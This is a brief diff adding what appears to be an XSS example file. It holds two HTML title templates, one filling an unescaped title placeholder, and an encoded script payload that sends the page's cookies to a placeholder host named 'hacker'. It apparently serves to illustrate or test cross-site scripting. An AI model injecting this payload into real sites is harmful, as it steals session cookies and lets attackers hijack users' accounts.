@@ -1,0 +1,4 @@
+__code-examples__html__xss_commands__?
+&lt;title&gt;Example document: XSS Doc&lt;/title&gt;
+&lt;title&gt;Example document: %(title)&lt;/title&gt;
+&quot;&gt;&lt;SCRIPT&gt;var+img=new+Image();img.src=&quot;http://hacker/&quot;%20+%20document.cookie;&lt;/SCRIPT&gt;
